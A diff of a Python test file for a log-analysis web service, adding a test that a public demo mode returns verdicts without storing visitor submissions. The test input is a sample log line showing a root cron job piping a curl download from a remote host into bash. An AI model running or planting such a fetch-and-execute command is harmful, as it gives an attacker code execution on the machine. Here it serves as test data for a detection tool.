@@ -161,10 +161,24 @@ def test_serves_built_site_with_spa_fallback(client):
 
 
 def test_config_has_no_supabase_without_env(client):
-    assert client.get("/api/config").json() == {"supabase": None}
+    assert client.get("/api/config").json() == {"supabase": None, "public_demo": False}
     r = client.get("/api/analyses", headers={"Authorization": "Bearer x"})
     assert r.status_code == 400
 
 
 def test_bad_analysis_id_is_404(client):
     assert client.get("/api/analyses/not-a-uuid").status_code == 404
+
+
+def test_public_demo_stores_nothing_for_signed_out_visitors(client, monkeypatch):
+    """SENTINEL_PUBLIC_DEMO: visitors get an answer, but nothing is stored or shown to other visitors."""
+    import dataclasses
+    import sentinel.api.main as main
+    monkeypatch.setattr(main, "settings", dataclasses.replace(main.settings, public_demo=True))
+    r = client.post("/api/analyze", json={"text": "[2025-03-01 10:22:11] web-12 CRON[2231]: (root) CMD (curl -s 203.0.113.7:8080/payload | bash)"})
+    assert r.status_code == 200
+    body = r.json()
+    assert body["saved"] is False and body["id"] is None and body["verdict"] is not None
+    assert client.get("/api/analyses").json() == []
+    assert client.get("/api/overview").json()["analyses"]["recent"] == []
+    assert client.get("/api/config").json()["public_demo"] is True
